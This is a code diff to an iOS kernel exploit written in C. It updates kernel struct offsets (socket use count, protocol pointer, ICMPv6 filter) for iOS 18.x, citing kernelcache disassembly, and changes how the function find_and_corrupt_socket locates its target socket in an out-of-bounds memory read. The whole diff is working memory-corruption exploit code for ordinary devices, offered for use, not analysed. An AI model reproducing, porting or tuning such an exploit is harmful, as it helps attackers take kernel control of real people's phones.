@@ -15,14 +15,16 @@ void IOSurfacePrefetchPages(IOSurfaceRef surface);
 #define FAILURE(c) {fflush(stdout); sleep(2); exit(c);}
 #define PRINT_VAR(var) {printf(#var ": %#llx\n", var); fflush(stdout); sleep(2);}
 
-// iOS 16.0+ struct layouts (verified against rooootdev/lara
-// kexploit/offsets.m, which is the working 17.0-18.7.1 implementation).
-// The upstream opa334 defaults (0x40/0x228/0x150/0x18/0x28) are the 15.x
-// values; only so_usecount actually moved (0x228 -> 0x22c).
+// iOS 18.0+ struct layouts.  Two independent sources agree:
+//   - rooootdev/lara kexploit/offsets.m, `if (>= 18.0)` block (line 878)
+//   - static disassembly of 22B83 kernelcache (analysis/kernel/OFFSETS_22B83.md)
+// The upstream opa334 defaults (0x228/0x150/0x18) are the iOS 15 values and are
+// wrong here: 18.x moved so_usecount to 0x254, so_proto to 0x20 and pulled
+// inp6_icmp6filt back to 0x148.
 #define OFFSET_PCB_SOCKET 0x40
-#define OFFSET_SOCKET_SO_COUNT 0x22c
-#define OFFSET_ICMP6FILT (0x138 + 0x18)
-#define OFFSET_SO_PROTO 0x18
+#define OFFSET_SOCKET_SO_COUNT 0x254
+#define OFFSET_ICMP6FILT 0x148
+#define OFFSET_SO_PROTO 0x20
 #define OFFSET_PR_INPUT 0x28
 
 #define OOB_OFFSET 0x100
@@ -511,7 +513,8 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 			found = memmem(readBuffer + searchStartIdx, OOB_SIZE - searchStartIdx, executableName, strlen(executableName));
 			if (found) {
 				pcbStartOffset = (uint64_t)found - (uint64_t)readBuffer & 0xFFFFFFFFFFFFFC00;
-				if (*(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8)) {
+				uint64_t gencnt = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + 0x78);
+				if (gencnt >= firstPcbId && gencnt <= lastPcbId) {
 					targetFound = true;
 					break;
 				}
